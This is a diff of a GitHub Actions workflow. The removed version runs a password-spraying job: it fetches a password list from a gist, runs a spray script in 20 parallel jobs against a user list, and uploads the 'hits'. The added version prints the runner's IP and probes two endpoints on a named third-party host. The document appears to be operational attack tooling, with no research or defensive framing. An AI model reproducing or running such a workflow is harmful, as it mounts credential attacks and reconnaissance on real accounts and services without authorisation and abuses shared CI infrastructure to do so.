@@ -1,23 +1,13 @@
-name: sprayw
+name: chk
 on: workflow_dispatch
-env:
-  OFF: 0
 jobs:
-  s:
+  p:
     runs-on: ubuntu-latest
-    timeout-minutes: 90
-    strategy:
-      fail-fast: false
-      matrix:
-        i: [0,1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19]
+    timeout-minutes: 10
     steps:
-      - uses: actions/checkout@v4
-      - name: getwl
-        run: curl -sLo pws.txt "https://gist.githubusercontent.com/jmtt89/7c5da21bb9ed9afc5db26c38a9e40fcd/raw/pws.txt" && wc -l pws.txt users.txt
-      - name: s
-        run: python3 spray3.py $OFF ${{ matrix.i }} 400
-      - uses: actions/upload-artifact@v4
-        with:
-          name: h${{ matrix.i }}
-          path: hits_$OFF.json
-          if-no-files-found: warn
+      - name: p
+        run: |
+          echo "ip=$(curl -s --max-time 15 https://api.ipify.org)"
+          for u in "https://elastic.messangi.me/kingslanding/docs" "https://elastic.messangi.me/raven/docs"; do
+            c=$(curl -sk --max-time 20 -o /tmp/b -w "%{http_code}" "$u"); echo "$u -> $c len=$(wc -c < /tmp/b) :: $(head -c 120 /tmp/b|tr -d '\n')"
+          done
